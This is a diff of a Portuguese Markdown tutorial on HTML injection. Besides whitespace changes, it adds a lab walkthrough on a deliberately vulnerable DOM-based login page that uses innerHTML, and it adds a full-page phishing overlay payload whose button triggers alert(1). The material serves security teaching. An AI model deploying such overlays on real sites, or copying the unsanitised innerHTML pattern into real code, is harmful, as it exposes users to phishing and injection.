@@ -1,5 +1,5 @@
 <div align="center">
-  <h1>HTML Injection</h1>
+	<h1>HTML Injection</h1>
 </div>
 
 Vulnerabilidade que permite a injeção de código HTML arbitrário em paginas web, servindo de porta para multiplos ataques, incluindo XSS, phising e defacement.
@@ -10,13 +10,13 @@ Diferente do XSS, seu foco é manipular a estrutura HTML com intuito de enganar 
 
 
 <div align="center">
-  <br>
-  <img src="https://cdn.acunetix.com/wp-content/uploads/2020/01/11111323/html-injection-910x478.png" alt="Imagem de HTML Injection" width=850 height=400>
-  <br>
+	<br>
+	<img src="https://cdn.acunetix.com/wp-content/uploads/2020/01/11111323/html-injection-910x478.png" alt="Imagem de HTML Injection" width=850 height=400>
+	<br>
 </div>
 <div align="center">
-  <br>
-  <h2>Tipos de HTML Injection</h2>
+	<br>
+	<h2>Tipos de HTML Injection</h2>
 </div>
 
 
@@ -39,9 +39,9 @@ são funções que interpretam strings como HTML e inserem o conteúdo na págin
 
 
 <div align="center">
-  <br>
-  <h2>Pontos de Exploração</h2>
-  <br>
+	<br>
+	<h2>Pontos de Exploração</h2>
+	<br>
 </div>
 
 
@@ -62,14 +62,15 @@ Segue alguns exemplos a explorar:
   <h2>Laboratório 1</h2>
 </div>
 <div align="center">
-  <img src="./lab01/imagens/lab_vuln1_deslogado.png" height=500 width=400>
-  <img src="./lab01/imagens/lab_vuln1_logado.png" height=500 width=400>
-  <br><br>
+	<img src="./lab01/imagens/lab_vuln1_deslogado.png" height=500 width=400>
+	<img src="./lab01/imagens/lab_vuln1_logado.png" height=500 width=400>
+	<br><br>
 </div>
 
 Este é um mini laboratório vulnerável, epecificamente de DOM-Based HTML Injection. Em seu código, o nome de usuário é pego do campo de entrada na tela de login e refletido na página pós-login.
 
 No código da página, temos um JavaScript que faz a incorporação HTML não sanitizada através da função innerHTML:
+
 ```javascript
 var secundario = document.createElement("div");
 secundario.classList.add("formulario");
@@ -82,3 +83,80 @@ secundario.innerHTML = `
 
 principal.appendChild(secundario);
 ```
+
+Como teste, utilizaremos um payload simples, apenas para testar como a página lida com a entrada de usuário (apesar de saber que é vulnerável).
+
+
+<div align="center">
+	<img src="./lab01/imagens/injecao_payload1.png" height=500 width=400>
+	<img src="./lab01/imagens/resultado_payload1.png" height=500 width=400>
+	<br><br>
+</div>
+
+
+Perceba que o payload utilizado foi interpretado e renderizado na página após o login, se verifcarmos o código da página, podemos notar que o payload foi incorporado, e agora faz parte da página.
+
+
+>Aviso: Como esse exemplo expecífico não é armazenado, ao recarregar a página, o payload é perdido, porém pode ocorrer de você encontrar um login com essa vulnerabilidade, que provavelmente será armazendado, pois ficara salvo como seu nome de usuário.
+
+
+<div align="center">
+	<img src="./lab01/imagens/fonte_payload1.png" height=500 width=400>
+	<br><br>
+</div>
+
+
+Comprovada a vulnerabilidade, vamos testar um payload mas complexo. Neste exemplo, criei um payload de phishing que sobreescreve a página inteira com outra página estruturalmente identica, e uma função JS no botão de retornar.
+
+```html
+<div
+   style="
+      position: absolute;
+      top: 0;
+      left: 0;
+      height: 100vh;
+      width: 100vw;
+      background-color: white;
+      z-index: 9999;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+   "
+>
+   <div
+      style="
+         height: 50%;
+         width: 30%;
+         border: 2px solid #ccc;
+         border-radius: 10px;
+         display: flex;
+         flex-flow: column nowrap;
+         gap: 20px;
+         justify-content: center;
+         align-items: center;
+      "
+   >
+      <h2 style="padding: 10px">Acesso Negado</h2>
+      <p>Usuario e senha Inválidos</p>
+      <button
+         style="
+            height: 15%;
+            width: 40%;
+            border: 1px solid darkgrey;
+            border-radius: 5px;
+            cursor: pointer;
+         "
+         onclick="alert(1)"
+      >
+         Voltar
+      </button>
+   </div>
+</div>
+
+```
+
+<div align="center">
+	<img src="./lab01/imagens/resultado_payload_phishing1.png" height=500 width=400>
+	<img src="./lab01/imagens/resultado_payload_phishing2.png" height=500 width=400>
+	<br><br>
+</div>
